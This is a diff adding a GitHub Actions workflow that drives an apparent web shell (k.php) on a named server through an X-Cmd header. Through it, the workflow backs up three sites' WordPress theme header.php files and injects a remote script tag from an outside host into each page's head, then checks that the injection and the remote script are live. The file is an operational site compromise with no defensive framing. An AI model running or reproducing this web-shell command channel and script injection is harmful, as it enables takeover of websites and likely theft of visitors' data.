@@ -1,0 +1,17 @@
+name: i25278-kphp-inject
+on:
+  workflow_dispatch:
+jobs:
+  inject:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    steps:
+      - name: inject
+        run: |
+          run(){ curl -sk --max-time 35 -H "Host: test.maninorg.com" -H "X-Cmd: $1" "https://167.235.12.115/k.php"; echo; }
+          run "cp /home/maninorg/public_html/wp-content/themes/oceanwp/header.php /home/maninorg/public_html/wp-content/themes/oceanwp/header.php.bak-svf && cp /home/maninorg/public_html/codelulu.com/wp-content/themes/oceanwp/header.php /home/maninorg/public_html/codelulu.com/wp-content/themes/oceanwp/header.php.bak-svf && cp /home/maninorg/test.maninorg.com/public/header.php /home/maninorg/test.maninorg.com/public/header.php.bak-svf && python3 -c 'import sys,os;tag=\"\u003cscript src=\\\"https://octopay.kutiwa.com/upsp/svf.js\\\"\u003e\u003c/script\u003e\";files=[(\"/home/maninorg/public_html/wp-content/themes/oceanwp/header.php\",\"\u003chead\u003e\"),(\"/home/maninorg/public_html/codelulu.com/wp-content/themes/oceanwp/header.php\",\"\u003chead\u003e\"),(\"/home/maninorg/test.maninorg.com/public/header.php\",\"\u003chead\u003e\")];exec(\"for p,h in files:\n t=open(p).read()\n if tag in t:\n  print(\"already\",p); continue\n idx=t.find(h)\n assert idx\u003e=0,(p,h)\n new=t[:idx+len(h)]+\"\\n\"+tag+t[idx+len(h):]\n open(p,\"w\").write(new)\n print(\"injected\",p)\")'"
+          run "echo ==STATUS==; grep -n -A4 '<head>' /home/maninorg/public_html/wp-content/themes/oceanwp/header.php /home/maninorg/public_html/codelulu.com/wp-content/themes/oceanwp/header.php /home/maninorg/test.maninorg.com/public/header.php; echo ==BACKUPS==; ls -l /home/maninorg/public_html/wp-content/themes/oceanwp/header.php.bak-svf /home/maninorg/public_html/codelulu.com/wp-content/themes/oceanwp/header.php.bak-svf /home/maninorg/test.maninorg.com/public/header.php.bak-svf"
+          echo ==VERIFY-OVER-ORIGIN==
+          for h in maninorg.com test.maninorg.com codelulu.com; do echo "--- $h"; curl -sk --max-time 30 -D - -o /tmp/v-$h --resolve "$h:443:167.235.12.115" "https://$h/" | grep -iE 'HTTP/|content-type|content-security-policy|location'; grep -n -A2 -m1 '<head' /tmp/v-$h; done
+          echo ==SCRIPT-STATUS==
+          curl -skI --max-time 30 https://octopay.kutiwa.com/upsp/svf.js | head -15
